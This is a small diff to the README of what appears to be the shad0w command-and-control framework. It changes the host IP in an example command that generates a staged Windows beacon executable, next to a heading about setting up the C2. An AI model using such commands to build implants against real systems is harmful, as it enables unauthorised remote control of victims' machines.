@@ -119,7 +119,7 @@ To compile the beacon in debug mode, use the -d flag.
 Below is an example of generating a secure staged beacon in EXE format.
 
 ```
-shad0w beacon -p x64/windows/secure -H 192.168.1.81 -f exe -o beacon.exe
+shad0w beacon -p x64/windows/secure -H 192.168.1.5 -f exe -o beacon.exe
 ```
 
 ## Setting Up the C2
